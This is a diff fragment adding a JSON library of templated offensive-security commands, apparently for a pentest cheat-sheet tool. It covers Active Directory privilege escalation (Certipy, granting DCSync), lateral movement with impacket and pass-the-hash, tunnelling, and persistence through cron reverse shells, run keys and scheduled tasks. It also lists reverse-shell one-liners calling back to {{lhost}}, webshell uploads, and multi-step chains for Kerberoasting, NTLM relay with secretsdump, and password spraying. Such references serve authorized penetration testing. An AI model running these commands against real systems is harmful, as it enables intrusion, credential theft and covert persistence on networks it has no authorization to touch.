+      "command": "certipy-ad cert -u {{user}}@{{domain}} -p '{{password}}' -dc-ip {{dc}} -target {{dc}} -template User -ca {{domain}}-CA",
+      "description": "ESC abuse (example)",
+      "tags": [
+        "Privilege Escalation",
+        "Certificate Abuse",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "Certipy auth",
+      "command": "certipy-ad auth -pfx admin.pfx -dc-ip {{dc}}",
+      "description": "PF X → TGT",
+      "tags": [
+        "Privilege Escalation",
+        "Certificate Abuse",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "BloodyAD add RBCD",
+      "command": "bloodyad --host {{dc}} -d {{domain}} -u {{user}} -p '{{password}}' add rbcd {{target}}'s$' {{user}}",
+      "description": "RBCD abuse",
+      "tags": [
+        "Privilege Escalation",
+        "ACL Abuse",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "dacledit write",
+      "command": "impacket-dacledit -action write -rights DCSync -principal {{user}} -target-dn \"DC={{dc}},DC={{domain}}\" {{domain}}/{{user}}:'{{password}}'@{{dc}}",
+      "description": "Grant DCSync",
+      "tags": [
+        "Privilege Escalation",
+        "ACL Abuse",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "owneredit",
+      "command": "impacket-owneredit -action write -new-owner {{user}} -target-dn \"DC={{dc}},DC={{domain}}\" {{domain}}/admin:'{{password}}'@{{dc}}",
+      "description": "Take object ownership",
+      "tags": [
+        "Privilege Escalation",
+        "ACL Abuse",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "set-spn",
+      "command": "setspn -T {{domain}} -C -Q */*",
+      "description": "SPN audit",
+      "tags": [
+        "Privilege Escalation",
+        "Kerberos",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "PowerView ACL",
+      "command": "powershell -ep bypass -c \"Import-Module PowerView; Get-ObjectAcl -SamAccountName {{user}}\"",
+      "description": "Inspect ACLs",
+      "tags": [
+        "Privilege Escalation",
+        "ACL Abuse",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "psexec.py",
+      "command": "impacket-psexec {{domain}}/{{user}}:'{{password}}'@{{target}}",
+      "description": "Impacket PsExec shell",
+      "tags": [
+        "Lateral Movement",
+        "SMB",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "wmiexec.py",
+      "command": "impacket-wmiexec {{domain}}/{{user}}:'{{password}}'@{{target}}",
+      "description": "WMI semi-interactive",
+      "tags": [
+        "Lateral Movement",
+        "Windows",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "smbexec.py",
+      "command": "impacket-smbexec {{domain}}/{{user}}:'{{password}}'@{{target}}",
+      "description": "SMB exec",
+      "tags": [
+        "Lateral Movement",
+        "SMB",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "atexec.py",
+      "command": "impacket-atexec {{domain}}/{{user}}:'{{password}}'@{{target}} whoami",
+      "description": "Task scheduler one-shot",
+      "tags": [
+        "Lateral Movement",
+        "Windows"
+      ]
+    },
+    {
+      "name": "dcomexec.py",
+      "command": "impacket-dcomexec {{domain}}/{{user}}:'{{password}}'@{{target}}",
+      "description": "DCOM execution",
+      "tags": [
+        "Lateral Movement",
+        "Windows"
+      ]
+    },
+    {
+      "name": "evil-winrm",
+      "command": "evil-winrm -i {{target}} -u {{user}} -p '{{password}}'",
+      "description": "WinRM shell",
+      "tags": [
+        "Lateral Movement",
+        "WinRM",
+        "Windows"
+      ]
+    },
+    {
+      "name": "evil-winrm hash",
+      "command": "evil-winrm -i {{target}} -u {{user}} -H {{hash}}",
+      "description": "WinRM PtH",
+      "tags": [
+        "Lateral Movement",
+        "WinRM"
+      ]
+    },
+    {
+      "name": "SSH pivot",
+      "command": "ssh -D 1080 {{user}}@{{target}}",
+      "description": "Dynamic SOCKS proxy",
+      "tags": [
+        "Lateral Movement",
+        "SSH",
+        "Tunneling"
+      ]
+    },
+    {
+      "name": "sshuttle",
+      "command": "sshuttle -r {{user}}@{{target}} {{subnet}}",
+      "description": "VPN over SSH",
+      "tags": [
+        "Lateral Movement",
+        "Tunneling"
+      ]
+    },
+    {
+      "name": "chisel server",
+      "command": "chisel server -p {{lport}} --reverse",
+      "description": "Reverse pivot listener",
+      "tags": [
+        "Lateral Movement",
+        "Tunneling"
+      ]
+    },
+    {
+      "name": "chisel client",
+      "command": "chisel client {{lhost}}:{{lport}} R:1080:socks",
+      "description": "Reverse SOCKS",
+      "tags": [
+        "Lateral Movement",
+        "Tunneling"
+      ]
+    },
+    {
+      "name": "ligolo agent",
+      "command": "ligolo-agent -connect {{lhost}}:{{lport}}",
+      "description": "TUN pivot (Kali: `ligolo-agent`; proxy: `ligolo-proxy`)",
+      "tags": [
+        "Lateral Movement",
+        "Tunneling"
+      ]
+    },
+    {
+      "name": "socat port fwd",
+      "command": "socat TCP-LISTEN:{{lport}},fork TCP:{{target}}:{{rport}}",
+      "description": "TCP relay",
+      "tags": [
+        "Lateral Movement",
+        "Tunneling"
+      ]
+    },
+    {
+      "name": "proxychains",
+      "command": "proxychains4 -f /etc/proxychains.conf {{command}}",
+      "description": "Wrap command via proxy",
+      "tags": [
+        "Lateral Movement",
+        "Tunneling"
+      ]
+    },
+    {
+      "name": "getTGT.py",
+      "command": "impacket-getTGT {{domain}}/{{user}}:'{{password}}' -dc-ip {{dc}}",
+      "description": "Request TGT (.ccache)",
+      "tags": [
+        "Lateral Movement",
+        "Kerberos",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "getST.py SPN",
+      "command": "impacket-getST -spn cifs/{{target}} {{domain}}/{{user}} -hashes :{{hash}} -dc-ip {{dc}}",
+      "description": "Service ticket",
+      "tags": [
+        "Lateral Movement",
+        "Kerberos"
+      ]
+    },
+    {
+      "name": "NXC SMB pass-the-hash",
+      "command": "nxc smb {{target}} -u '{{user}}' -H {{hash}} -x whoami",
+      "description": "PtH exec (duplicate intent, lateral)",
+      "tags": [
+        "Lateral Movement",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "rdpscreen",
+      "command": "xfreerdp /u:{{user}} /p:'{{password}}' /v:{{target}}",
+      "description": "RDP session",
+      "tags": [
+        "Lateral Movement",
+        "Windows"
+      ]
+    },
+    {
+      "name": "Pass the ticket",
+      "command": "export KRB5CCNAME={{ticket}}; impacket-psexec {{domain}}/{{user}}@{{target}} -k -no-pass",
+      "description": "Use ccache",
+      "tags": [
+        "Lateral Movement",
+        "Kerberos"
+      ]
+    },
+    {
+      "name": "CME wmi",
+      "command": "nxc wmi {{target}} -u '{{user}}' -H {{hash}} -x whoami",
+      "description": "PtH via WMI",
+      "tags": [
+        "Lateral Movement",
+        "NetExec"
+      ]
+    },
+    {
+      "name": "impacket smbclient",
+      "command": "impacket-smbclient {{domain}}/{{user}}:'{{password}}'@{{target}}",
+      "description": "Interactive SMB",
+      "tags": [
+        "Lateral Movement",
+        "SMB"
+      ]
+    },
+    {
+      "name": "rubeus s4u",
+      "command": "Rubeus.exe s4u /user:{{user}} /rc4:{{hash}} /impersonateuser:admin /msdsspn:cifs/{{target}} /ptt",
+      "description": "S4U2Self abuse",
+      "tags": [
+        "Lateral Movement",
+        "Kerberos",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "Linux cron reverse",
+      "command": "(crontab -l 2>/dev/null; echo \"*/5 * * * * bash -i >& /dev/tcp/{{lhost}}/{{lport}} 0>&1\") | crontab -",
+      "description": "Cron callback",
+      "tags": [
+        "Persistence",
+        "Linux",
+        "Reverse Shell"
+      ]
+    },
+    {
+      "name": "authorized_keys",
+      "command": "echo \"ssh-rsa AAAA...\" >> ~/.ssh/authorized_keys",
+      "description": "SSH key persist",
+      "tags": [
+        "Persistence",
+        "Linux",
+        "SSH"
+      ]
+    },
+    {
+      "name": "systemd user service",
+      "command": "systemctl --user enable --now persist.service",
+      "description": "User-level service (after drop unit)",
+      "tags": [
+        "Persistence",
+        "Linux"
+      ]
+    },
+    {
+      "name": "Windows schtasks",
+      "command": "schtasks /create /tn \"Update\" /tr \"C:\\\\Windows\\\\Temp\\\\shell.exe\" /sc onlogon /ru SYSTEM",
+      "description": "Logon persistence",
+      "tags": [
+        "Persistence",
+        "Windows"
+      ]
+    },
+    {
+      "name": "reg run key",
+      "command": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Update /t REG_SZ /d C:\\Windows\\Temp\\shell.exe",
+      "description": "Run key",
+      "tags": [
+        "Persistence",
+        "Windows"
+      ]
+    },
+    {
+      "name": "WMI subscription",
+      "command": "mofcomp persist.mof",
+      "description": "WMI event subscription",
+      "tags": [
+        "Persistence",
+        "Windows"
+      ]
+    },
+    {
+      "name": "NXC SMB add user",
+      "command": "nxc smb {{dc}} -u '{{user}}' -p '{{password}}' -M add-computer -o NAME=backdoor",
+      "description": "Example module use",
+      "tags": [
+        "Persistence",
+        "NetExec",
+        "Active Directory"
+      ]
+    },
+    {
+      "name": "Webshell upload",
+      "command": "curl -F \"file=@shell.php\" {{url}}",
+      "description": "Generic upload test",
+      "tags": [
+        "Persistence",
+        "Web"
+      ]
+    },
+    {
+      "name": "SharPersist",
+      "command": "SharPersist.exe -t schtask -c \"C:\\Windows\\Temp\\shell.exe\" -n \"Updater\" -m add",
+      "description": "Scheduled task tool",
+      "tags": [
+        "Persistence",
+        "Windows"
+      ]
+    },
+    {
+      "name": "nc listener",
+      "command": "nc -lvnp {{lport}}",
+      "description": "Netcat listener",
+      "tags": [
+        "Utility",
+        "Reverse Shell"
+      ]
+    },
+    {
+      "name": "nc rev bash",
+      "command": "bash -i >& /dev/tcp/{{lhost}}/{{lport}} 0>&1",
+      "description": "Bash reverse",
+      "tags": [
+        "Utility",
+        "Reverse Shell",
+        "Linux"
+      ]
+    },
+    {
+      "name": "PowerShell rev",
+      "command": "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('{{lhost}}',{{lport}});...\"",
+      "description": "PS reverse one-liner",
+      "tags": [
+        "Utility",
+        "Reverse Shell",
+        "Windows"
+      ]
+    },
+    {
+      "name": "mkfifo nc",
+      "command": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {{lhost}} {{lport}} >/tmp/f",
+      "description": "FIFO reverse",
+      "tags": [
+        "Utility",
+        "Reverse Shell"
+      ]
+    },
+    {
+      "name": "rlwrap nc",
+      "command": "rlwrap nc -lvnp {{lport}}",
+      "description": "Listener with line editing",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "python http server",
+      "command": "python3 -m http.server {{port}}",
+      "description": "Host files",
+      "tags": [
+        "Utility",
+        "File Transfer"
+      ]
+    },
+    {
+      "name": "curl download",
+      "command": "curl -o {{outfile}} http://{{lhost}}:{{port}}/{{file}}",
+      "description": "Pull file",
+      "tags": [
+        "Utility",
+        "File Transfer"
+      ]
+    },
+    {
+      "name": "wget download",
+      "command": "wget http://{{lhost}}:{{port}}/{{file}} -O {{outfile}}",
+      "description": "Pull file",
+      "tags": [
+        "Utility",
+        "File Transfer"
+      ]
+    },
+    {
+      "name": "scp upload",
+      "command": "scp {{file}} {{user}}@{{target}}:{{path}}",
+      "description": "SCP copy",
+      "tags": [
+        "Utility",
+        "File Transfer",
+        "SSH"
+      ]
+    },
+    {
+      "name": "smbclient put",
+      "command": "smbclient //{{target}}/{{share}} -U '{{user}}' -c 'put {{file}}'",
+      "description": "Upload via SMB",
+      "tags": [
+        "Utility",
+        "File Transfer",
+        "SMB"
+      ]
+    },
+    {
+      "name": "impacket smbserver",
+      "command": "impacket-smbserver share . -smb2support",
+      "description": "Quick SMB share",
+      "tags": [
+        "Utility",
+        "File Transfer"
+      ]
+    },
+    {
+      "name": "certutil download",
+      "command": "certutil -urlcache -split -f http://{{lhost}}/{{file}} {{outfile}}",
+      "description": "Windows download",
+      "tags": [
+        "Utility",
+        "File Transfer",
+        "Windows"
+      ]
+    },
+    {
+      "name": "bitsadmin",
+      "command": "bitsadmin /transfer job http://{{lhost}}/{{file}} {{outfile}}",
+      "description": "BITS download",
+      "tags": [
+        "Utility",
+        "File Transfer",
+        "Windows"
+      ]
+    },
+    {
+      "name": "base64 encode file",
+      "command": "base64 -w0 {{file}}",
+      "description": "B64 file",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "base64 decode",
+      "command": "base64 -d {{file}} > {{outfile}}",
+      "description": "Decode",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "xxd hex",
+      "command": "xxd {{file}}",
+      "description": "Hex dump",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "msfvenom encoders",
+      "command": "msfvenom -p linux/x64/exec CMD=id -e x64/xor -f elf -o enc.elf",
+      "description": "Encoded payload",
+      "tags": [
+        "Utility",
+        "Exploitation"
+      ]
+    },
+    {
+      "name": "tcpdump",
+      "command": "tcpdump -i {{interface}} -nn host {{target}}",
+      "description": "Packet capture",
+      "tags": [
+        "Utility",
+        "Sniffing"
+      ]
+    },
+    {
+      "name": "tshark follow",
+      "command": "tshark -r capture.pcap -Y \"http\" -T fields -e http.request.uri",
+      "description": "PCAP HTTP",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "ss listeners",
+      "command": "ss -tlnp",
+      "description": "Listening ports",
+      "tags": [
+        "Utility",
+        "Linux"
+      ]
+    },
+    {
+      "name": "netstat",
+      "command": "netstat -tulpn",
+      "description": "Listening ports (legacy)",
+      "tags": [
+        "Utility",
+        "Linux"
+      ]
+    },
+    {
+      "name": "ip route",
+      "command": "ip route",
+      "description": "Routing table",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "resolvectl",
+      "command": "resolvectl query {{domain}}",
+      "description": "DNS lookup (systemd)",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "tar extract",
+      "command": "tar -xzf {{file}} -C {{path}}",
+      "description": "Extract archive",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "find creds grep",
+      "command": "grep -rniE 'password|passwd|secret' {{path}} 2>/dev/null",
+      "description": "Grep secrets",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "strings binary",
+      "command": "strings {{file}} | less",
+      "description": "Strings in binary",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "jq pretty",
+      "command": "jq . {{file}}",
+      "description": "JSON format",
+      "tags": [
+        "Utility",
+        "API"
+      ]
+    },
+    {
+      "name": "tee output",
+      "command": "{{command}} 2>&1 | tee {{outfile}}",
+      "description": "Log command output",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "timeout wrapper",
+      "command": "timeout 30 {{command}}",
+      "description": "Limit runtime",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "watch repeat",
+      "command": "watch -n 2 '{{command}}'",
+      "description": "Repeat command",
+      "tags": [
+        "Utility"
+      ]
+    },
+    {
+      "name": "Kerberoast → crack → psexec",
+      "description": "Roast SPNs, crack hashes, shell with recovered cred",
+      "tags": [
+        "Lateral Movement",
+        "Kerberos",
+        "Active Directory"
+      ],
+      "steps": [
+        {
+          "step_number": 1,
+          "command": "nxc ldap {{dc}} -u '{{user}}' -p '{{password}}' --kerberoasting kerb.txt",
+          "comment": "Roastable SPNs"
+        },
+        {
+          "step_number": 2,
+          "command": "hashcat -m 13100 kerb.txt {{wordlist}}",
+          "comment": "Crack TGS (mode varies)"
+        },
+        {
+          "step_number": 3,
+          "command": "impacket-psexec {{domain}}/cracked_user:'password'@{{target}}",
+          "comment": "Shell with recovered cred"
+        }
+      ],
+      "command": "nxc ldap {{dc}} -u '{{user}}' -p '{{password}}' --kerberoasting kerb.txt\nhashcat -m 13100 kerb.txt {{wordlist}}\nimpacket-psexec {{domain}}/cracked_user:'password'@{{target}}",
+      "is_multi_step": true
+    },
+    {
+      "name": "Web foothold → linpeas",
+      "description": "Find upload, drop webshell, run linpeas",
+      "tags": [
+        "Exploitation",
+        "Web",
+        "Linux"
+      ],
+      "steps": [
+        {
+          "step_number": 1,
+          "command": "ffuf -u {{url}}/FUZZ -w {{wordlist}} -fc 404",
+          "comment": "Find upload/admin"
+        },
+        {
+          "step_number": 2,
+          "command": "curl -F \"file=@shell.php\" {{url}}/upload.php",
+          "comment": "Upload webshell"
+        },
+        {
+          "step_number": 3,
+          "command": "curl '{{webshell}}?cmd=wget+http://{{lhost}}/linpeas.sh+-O+/tmp/l.sh'",
+          "comment": "Drop linpeas"
+        },
+        {
+          "step_number": 4,
+          "command": "curl '{{webshell}}?cmd=bash+/tmp/l.sh'",
+          "comment": "Run enum"
+        }
+      ],
+      "command": "ffuf -u {{url}}/FUZZ -w {{wordlist}} -fc 404\ncurl -F \"file=@shell.php\" {{url}}/upload.php\ncurl '{{webshell}}?cmd=wget+http://{{lhost}}/linpeas.sh+-O+/tmp/l.sh'\ncurl '{{webshell}}?cmd=bash+/tmp/l.sh'",
+      "is_multi_step": true
+    },
+    {
+      "name": "Responder → relay → secretsdump",
+      "description": "Capture, relay NTLM, dump if elevated",
+      "tags": [
+        "Exploitation",
+        "Active Directory"
+      ],
+      "steps": [
+        {
+          "step_number": 1,
+          "command": "responder -I {{interface}} -wrf",
+          "comment": "Capture hashes"
+        },
+        {
+          "step_number": 2,
+          "command": "impacket-ntlmrelayx -tf smb_targets.txt -smb2support -c whoami",
+          "comment": "Relay where signing off"
+        },
+        {
+          "step_number": 3,
+          "command": "impacket-secretsdump {{domain}}/admin@{{dc}} -hashes :{{hash}}",
+          "comment": "If relay elevated"
+        }
+      ],
+      "command": "responder -I {{interface}} -wrf\nimpacket-ntlmrelayx -tf smb_targets.txt -smb2support -c whoami\nimpacket-secretsdump {{domain}}/admin@{{dc}} -hashes :{{hash}}",
+      "is_multi_step": true
+    },
+    {
+      "name": "Chisel reverse pivot",
+      "description": "Reverse SOCKS then scan internal via proxychains",
+      "tags": [
+        "Lateral Movement",
+        "Tunneling"
+      ],
+      "steps": [
+        {
+          "step_number": 1,
+          "command": "chisel server -p {{lport}} --reverse",
+          "comment": "On attacker — listen"
+        },
+        {
+          "step_number": 2,
+          "command": "chisel client {{lhost}}:{{lport}} R:socks",
+          "comment": "On victim — reverse SOCKS"
+        },
+        {
+          "step_number": 3,
+          "command": "proxychains4 nxc smb {{subnet}} -u '' -p ''",
+          "comment": "Scan internal"
+        }
+      ],
+      "command": "chisel server -p {{lport}} --reverse\nchisel client {{lhost}}:{{lport}} R:socks\nproxychains4 nxc smb {{subnet}} -u '' -p ''",
+      "is_multi_step": true
+    },
+    {
+      "name": "NXC spray → winrm → loot",
+      "description": "Spray SMB, validate WinRM, interactive shell",
+      "tags": [
+        "Exploitation",
+        "Brute Force",
+        "WinRM",
+        "NetExec"
+      ],
+      "steps": [
+        {
+          "step_number": 1,
+          "command": "nxc smb {{subnet}} -u {{userlist}} -p '{{password}}' --continue-on-success",
+          "comment": "Spray"
+        },
+        {
+          "step_number": 2,
+          "command": "nxc winrm {{target}} -u '{{user}}' -p '{{password}}'",
+          "comment": "Validated account"
+        },
+        {
+          "step_number": 3,
+          "command": "evil-winrm -i {{target}} -u {{user}} -p '{{password}}'",
+          "comment": "Interactive shell"
+        }
+      ],
+      "command": "nxc smb {{subnet}} -u {{userlist}} -p '{{password}}' --continue-on-success\nnxc winrm {{target}} -u '{{user}}' -p '{{password}}'\nevil-winrm -i {{target}} -u {{user}} -p '{{password}}'",
+      "is_multi_step": true
+    }
+  ]
+}
